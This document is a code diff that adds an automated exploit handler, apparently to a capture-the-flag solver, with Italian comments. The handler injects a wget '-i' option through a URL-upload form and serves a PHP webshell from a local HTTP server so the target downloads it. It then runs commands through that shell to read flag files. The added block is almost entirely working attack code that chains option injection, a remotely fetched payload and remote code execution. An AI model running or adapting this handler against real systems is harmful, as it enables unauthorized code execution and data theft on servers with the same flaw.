@@ -5937,6 +5937,67 @@ def _of_client_aes(url, grab):
         grab(bb or "", "overfit client-aes login")
 
 
+@overfit("wget -i option-injection", "upload 'scarica da URL' con wget, filtro charset+.jpg ma "
+         "SENZA spazi: '-ifile.jpg' = 'wget -i file.jpg' scarica gli URL scritti DENTRO il file "
+         "(non filtrati) -> webshell PHP -> RCE -> flag. Ospita i payload con un http.server stdlib "
+         "(il target deve raggiungerti; se e' remoto esporta WGET_OOB=<base-url-pubblica>).")
+def _of_wget_iopt(url, grab):
+    import os as _os, socket, threading
+    from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+    host = urllib.parse.urlsplit(url).hostname
+    SHELL = b'<?php system($_GET["c"]); ?>'
+    oob = _os.environ.get("WGET_OOB", "").rstrip("/")
+    srv, hits = None, []
+    if oob:
+        base = oob                                       # payload gia' ospitati dall'utente
+    else:
+        files = {"/sol.php": SHELL, "/payload.jpg": b""}
+        class H(BaseHTTPRequestHandler):
+            def log_message(self, *a): pass
+            def do_GET(self):
+                hits.append(self.path)
+                d = files.get(self.path.split("?")[0])
+                self.send_response(200 if d is not None else 404)
+                self.end_headers()
+                if d is not None:
+                    self.wfile.write(d)
+        srv = ThreadingHTTPServer(("0.0.0.0", 0), H)
+        port = srv.server_address[1]
+        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        try:
+            s.connect((host, 80)); ip = s.getsockname()[0]
+        finally:
+            s.close()
+        base = f"http://{ip}:{port}"
+        files["/payload.jpg"] = (base + "/sol.php\n").encode()   # cosa scarichera' wget -i
+        threading.Thread(target=srv.serve_forever, daemon=True).start()
+        print(f"     [oob] servo i payload su {base} (il target deve raggiungermi; se remoto: WGET_OOB=<url pubblico>)")
+    try:
+        inv = inventory(crawl(url)[0])
+        form = next((f for f in inv["forms"] if [n for n, ty, _ in f["fields"] if ty in ("text", "")]), None)
+        if not form:
+            return
+        field = next(n for n, ty, _ in form["fields"] if ty in ("text", ""))
+        base_data = {n: v for n, _, v in form["fields"]}
+        _, _, b1, _ = _submit(form, dict(base_data, **{field: base + "/payload.jpg"}), "overfit wget step1")
+        m = re.search(r'uploads/[a-f0-9]+/', b1 or "")   # la cartella e' nel link della risposta
+        if not m:
+            return
+        updir = m.group(0)
+        _submit(form, dict(base_data, **{field: "-ipayload.jpg"}), "overfit wget step2")        # wget -i -> shell
+        if srv and not hits:
+            print("     [oob] il target non mi ha contattato: non mi raggiunge. Ospita i payload su un "
+                  "URL pubblico e rilancia con WGET_OOB=<base>")
+        shell = urllib.parse.urljoin(url, updir + "sol.php")
+        for cmd in ("cat /flag.txt", "cat /flag",
+                    "find / -maxdepth 4 -iname 'flag*' -type f -exec cat {} + 2>/dev/null"):
+            _, _, out, _ = http(shell + "?" + urllib.parse.urlencode({"c": cmd}), note=f"overfit wget RCE: {cmd}", timeout=8)
+            grab(out or "", "overfit wget-i RCE")
+    finally:
+        if srv:
+            srv.shutdown()
+
+
 def _overfit_run(url, got):
     """Esegue gli handler OVERFIT UNO A UNO sul medesimo 'got', fermandosi alla prima flag.
     Condiviso da t_overfit (comando diretto) e dalla cascata automatica di t_auto."""
